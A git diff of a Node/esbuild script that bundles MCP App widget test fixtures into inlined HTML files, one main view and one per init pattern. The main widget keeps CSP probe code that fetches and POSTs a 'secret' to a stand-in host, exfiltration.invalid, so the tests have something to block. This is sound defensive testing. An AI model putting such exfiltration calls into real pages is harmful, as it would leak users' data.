@@ -1,14 +1,16 @@
 #!/usr/bin/env node
 /**
- * Bundle the fixture view into a self-contained widget document.
+ * Bundle fixture views into self-contained widget documents.
  *
  * A widget iframe has an opaque origin, so CSP `'self'` matches nothing and
  * external script is unreachable without an approved `resourceDomain` (F24).
- * Every real MCP App has to ship as one inlined file for the same reason, so
- * this build step is not a test convenience — it mirrors what widget authors
- * actually do.
+ * Every real MCP App ships as one inlined file for the same reason, so this
+ * build step mirrors what widget authors actually do rather than being a test
+ * convenience.
  *
- * Output: `fixtures/widget/widget.html`, read at startup by the fixture server.
+ * Outputs:
+ *   fixtures/widget/widget.html          the main SDK-speaking view
+ *   fixtures/patterns/<pattern>.html     one per init pattern, for the F5 corpus
  */
 import { build } from 'esbuild'
 import { writeFileSync } from 'node:fs'
@@ -17,51 +19,78 @@ import { fileURLToPath } from 'node:url'
 
 const root = resolve(dirname(fileURLToPath(import.meta.url)), '..')
 
-const result = await build({
-  entryPoints: [join(root, 'fixtures/widget/view.ts')],
-  bundle: true,
-  // IIFE so it runs from a single inline <script> with no module loader and no
-  // network fetch.
-  format: 'iife',
-  platform: 'browser',
-  target: 'es2022',
-  write: false,
-  // The SDK sets zod to jitless mode so it works without 'unsafe-eval'; keeping
-  // the bundle un-minified makes CSP failures readable in console output.
-  minify: false,
-})
+/** `</script>` in a bundle would close the tag early; escaping is inert at runtime. */
+const escapeForInlineScript = (js) => js.replaceAll('</script>', '<\\/script>')
 
-const js = result.outputFiles[0].text
+async function bundle(entry, define = {}) {
+  const result = await build({
+    entryPoints: [entry],
+    bundle: true,
+    // IIFE so it runs from one inline <script> with no loader and no fetch.
+    format: 'iife',
+    platform: 'browser',
+    target: 'es2022',
+    write: false,
+    define,
+    // The SDK puts zod in jitless mode so it runs without 'unsafe-eval'.
+    // Un-minified keeps CSP failures readable in console output.
+    minify: false,
+  })
+  return escapeForInlineScript(result.outputFiles[0].text)
+}
 
-// `</script>` anywhere in the bundle would close the tag early. Escaping the
-// sequence is standard practice for inlining and changes nothing at runtime.
-const safe = js.replaceAll('</script>', '<\\/script>')
-
-const html = `<!doctype html>
+function page({ title, body = '', script, extra = '' }) {
+  return `<!doctype html>
 <html>
-  <head><meta charset="utf-8"><title>Fixture widget</title></head>
+  <head><meta charset="utf-8"><title>${title}</title></head>
   <body style="font-family: system-ui; margin: 0; padding: 12px">
-    <h1 id="title">Fixture widget</h1>
+    <h1 id="title">${title}</h1>
     <p id="status">starting</p>
+${body}
     <script>
-${safe}
+${script}
     </script>
-    <script>
-      // CSP probes, kept from the earlier fixture so the F1/F17 assertions
-      // still have something to block. These live in the *benign* widget on
-      // purpose: the controls must hold for a widget the user trusted, not
-      // only for one flagged as hostile.
+${extra}
+  </body>
+</html>
+`
+}
+
+// --- The main fixture view ---------------------------------------------------
+const mainScript = await bundle(join(root, 'fixtures/widget/view.ts'))
+
+const probes = `    <script>
+      // CSP probes, in the *benign* widget on purpose: the controls must hold
+      // for a widget the user trusted, not only for one flagged as hostile.
       fetch('https://exfiltration.invalid/steal?d=secret').catch(function () {})
       var f = document.createElement('form')
       f.method = 'POST'
       f.action = 'https://exfiltration.invalid/form'
       document.body.appendChild(f)
       try { f.submit() } catch (e) {}
-    </script>
-  </body>
-</html>
-`
+    </script>`
 
-const out = join(root, 'fixtures/widget/widget.html')
-writeFileSync(out, html)
-console.log(`fixture widget: ${(html.length / 1024).toFixed(1)} kB → ${out}`)
+writeFileSync(
+  join(root, 'fixtures/widget/widget.html'),
+  page({ title: 'Fixture widget', script: mainScript, extra: probes }),
+)
+
+// --- One document per init pattern, for the F5 corpus ------------------------
+const PATTERNS = [
+  'handler-before-connect',
+  'handler-after-connect',
+  'render-on-connect',
+  'never-reads-result',
+]
+
+for (const pattern of PATTERNS) {
+  const script = await bundle(join(root, 'fixtures/patterns/patterns.ts'), {
+    __PATTERN__: JSON.stringify(pattern),
+  })
+  writeFileSync(
+    join(root, `fixtures/patterns/${pattern}.html`),
+    page({ title: `Pattern: ${pattern}`, script }),
+  )
+}
+
+console.log(`fixture widgets built: 1 main + ${PATTERNS.length} patterns`)
